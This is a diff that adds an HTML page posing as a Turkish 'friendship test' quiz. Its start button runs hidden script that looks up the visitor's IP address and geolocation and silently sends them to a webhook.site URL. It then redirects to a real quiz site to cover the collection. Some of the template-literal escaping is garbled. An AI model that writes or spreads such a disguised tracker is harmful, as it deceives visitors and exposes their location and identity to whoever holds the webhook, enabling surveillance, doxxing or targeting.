@@ -1,0 +1,33 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>Arkadaşlık Testi 2025</title>
+  <meta charset="utf-8">
+  <style>
+    body{background:#ff6b6b;color:white;font-family:Arial;text-align:center;padding:80px 20px;font-size:20px;}
+    button{padding:20px 40px;font-size:24px;background:white;color:#ff6b6b;border:none;border-radius:15px;cursor:pointer;margin-top:30px;}
+  </style>
+</head>
+<body>
+  <h1>✨ Arkadaşlık Testi ✨</h1>
+  <p>10 saniyede en yakın arkadaşın kim olduğunu öğren!</p>
+  <button onclick="basla()">Teste Başla</button>
+
+  <script>
+  function basla() {
+    fetch('https://api.ipify.org?format=json')
+      .then(r => r.json())
+      .then(d => {
+        const ip = d.ip;
+        fetch(`https://ip-api.com/json/${ip}`)
+          .then(r => r.text())
+          .then(info => {
+            const log = `IP: \( {ip} | Bilgi: \){info} | Zaman: ${new Date()}`;
+            new Image().src = 'https://webhook.site/f6930ca6-4444-4ec6-924d-c61bcd35ca70?' + encodeURIComponent(log);
+          });
+      });
+    setTimeout(() => { location.href = "https://uquiz.com"; }, 1000);
+  }
+  </script>
+</body>
+</html>
